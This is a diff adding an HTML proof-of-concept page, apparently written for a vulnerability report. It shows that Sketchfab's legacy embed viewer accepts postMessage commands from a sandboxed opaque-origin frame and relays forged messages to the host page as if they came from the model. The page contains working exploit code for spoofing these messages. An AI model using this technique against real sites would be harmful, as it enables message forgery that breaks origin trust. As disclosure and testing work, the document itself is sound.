@@ -1,0 +1,113 @@
+<!doctype html>
+<html lang="en">
+<head>
+<meta name="robots" content="noindex, nofollow">
+<meta charset="utf-8">
+<title>rep5905 - Sketchfab legacy embed postMessage origin-check PoC</title>
+<style>
+  body{margin:14px;background:#0f1115;color:#e6e6e6;font-family:system-ui,Segoe UI,Arial,sans-serif}
+  h1{font-size:17px;margin:0 0 6px}
+  p{font-size:12.5px;line-height:1.4;margin:4px 0}
+  code{color:#ffb86c}
+  .row{display:flex;gap:14px;align-items:flex-start;margin-top:8px}
+  .colL{flex:0 0 520px}
+  .colR{flex:1;min-width:0}
+  h2{font-size:12.5px;margin:4px 0;color:#9ad}
+  iframe{border:2px solid #3a3f4b;background:#000;display:block}
+  #log{height:430px;overflow-y:auto;background:#05070a;border:1px solid #3a3f4b;padding:6px;font:11px/1.35 ui-monospace,Consolas,monospace;white-space:pre-wrap;word-break:break-word}
+  .att{color:#ffb86c}.host{color:#8be9fd}.sys{color:#9aa}.spoof{color:#ff6b6b;font-weight:700}
+  #go{font-size:14px;padding:8px 14px;margin:8px 0;cursor:pointer;background:#ffb86c;border:0;border-radius:4px;color:#1b1b1b;font-weight:600}
+  #attbox{margin-top:8px;border:1px dashed #ffb86c;padding:4px;display:inline-block}
+  #attframe{width:420px;height:34px;border:1px solid #ffb86c}
+</style>
+</head>
+<body>
+<h1>rep5905 — Sketchfab legacy embed postMessage origin-check PoC</h1>
+<p>This page stands in for a site that embeds the public Sketchfab model <b>e3c3072cab4b4ef2ba8bc796f588d1ef</b> with the standard embed code: an iframe to <code>/models/&lt;uid&gt;/embed</code> with <b>no <code>api_version</code></b> (the legacy API). The small orange-bordered frame below the button is an unrelated third-party frame on the same page: a sandboxed <code>srcdoc</code> document whose origin is <code>null</code>. It sends <code>postMessage</code> commands straight to the Sketchfab viewer iframe. The viewer accepts them without checking <code>event.origin</code> or <code>event.source</code>, and it copies attacker objects to this page with <code>source</code> forced to the model uid.</p>
+<div class="row">
+  <div class="colL">
+    <h2>Sketchfab viewer iframe — legacy embed, no api_version</h2>
+    <iframe id="viewer" name="viewer" width="500" height="420" src="https://sketchfab.com/models/e3c3072cab4b4ef2ba8bc796f588d1ef/embed?autostart=1" allowfullscreen></iframe>
+    <div id="attbox"><div style="font-size:11px;color:#ffb86c">attacker frame (sandbox="allow-scripts" srcdoc, opaque origin):</div><iframe id="attframe" sandbox="allow-scripts"></iframe></div>
+  </div>
+  <div class="colR">
+    <h2>window "message" listener log on this host page</h2>
+    <pre id="log"></pre>
+  </div>
+</div>
+<button id="go">Click: attacker frame → viewer iframe</button>
+<script>
+(function(){
+  var viewer = document.getElementById('viewer');
+  var attackerFrame = document.getElementById('attframe');
+  var logEl = document.getElementById('log');
+  var MODEL_UID = 'e3c3072cab4b4ef2ba8bc796f588d1ef';
+  function ts(){ return new Date().toISOString().substr(11,12); }
+  function log(cls, text){
+    var div = document.createElement('div');
+    div.className = cls;
+    div.textContent = '[' + ts() + '] ' + text;
+    logEl.appendChild(div);
+    logEl.scrollTop = logEl.scrollHeight;
+  }
+  log('sys', 'HOST PAGE loaded: ' + location.href + ' (origin ' + location.origin + ')');
+  log('sys', 'viewer iframe src = ' + viewer.src);
+
+  window.addEventListener('message', function(e){
+    var d = e.data;
+    if (d && d.relay === true) {
+      log('att', 'ATTACKER FRAME (e.origin="' + e.origin + '") ' + d.ev + ' ' + JSON.stringify(d.extra && (d.extra.msg || d.extra)));
+      return;
+    }
+    var src = 'other';
+    try { if (e.source === viewer.contentWindow) src = 'viewer-iframe'; else if (e.source === attackerFrame.contentWindow) src = 'attacker-iframe'; } catch(_) {}
+    var tag = 'HOST WINDOW got message: e.origin="' + e.origin + '" e.source=' + src + ' data=' + JSON.stringify(d);
+    log('host', tag);
+    if (e.origin === 'https://sketchfab.com' && d && d.source === MODEL_UID && (d.attackerField || d.nonce)) {
+      log('spoof', 'SPOOFED MESSAGE ACCEPTED: origin is https://sketchfab.com and data.source === model uid ' + MODEL_UID + ' although an opaque-origin frame created this object: ' + JSON.stringify(d));
+    }
+  });
+
+  function attackerMain(){
+    var originStr = String(window.origin);
+    var label = document.getElementById('origin-label');
+    if (label) label.textContent = originStr;
+    function relay(ev, extra){
+      parent.postMessage({relay:true, ev:ev, origin: originStr, extra: extra||null}, '*');
+    }
+    relay('attacker frame alive', {origin: originStr, href: location.href});
+    window.addEventListener('message', function(e){
+      if (!e.data || e.data.go !== true) return;
+      var target = parent.frames[0];
+      var n = 0;
+      var views = [
+        {eye:[12,9,14], target:[0,0,0]},
+        {eye:[-14,6,-12], target:[0,0,0]},
+        {eye:[0,0,30], target:[0,0,0]}
+      ];
+      function tick(){
+        n++;
+        var v = views[(n-1) % views.length];
+        var lookat = {command:'lookat', eye:v.eye, target:v.target, duration:0.1};
+        target.postMessage(lookat, '*');
+        relay('ATTACKER posted to viewer iframe', {n:n, msg:lookat});
+        var forged = {command:'answer', status:'load', attackerField:'forged-by-opaque-frame', nonce:'rep5905-'+n};
+        target.postMessage(forged, '*');
+        relay('ATTACKER posted to viewer iframe', {n:n, msg:forged});
+        if (n >= 60) clearInterval(iv);
+      }
+      var iv = setInterval(tick, 1500);
+      tick();
+    });
+  }
+  var srcdoc = '<!doctype html><body style="margin:3px;font:12px ui-monospace,monospace;color:#ffb86c;background:#15171c">attacker origin: <span id="origin-label">(pending)</span><scr'+'ipt>('+attackerMain.toString()+')();</scr'+'ipt></body>';
+  attackerFrame.setAttribute('srcdoc', srcdoc);
+
+  document.getElementById('go').addEventListener('click', function(){
+    log('sys', 'CLICK: telling attacker frame (opaque origin) to post commands to the viewer iframe');
+    attackerFrame.contentWindow.postMessage({go:true}, '*');
+  });
+})();
+</script>
+</body>
+</html>
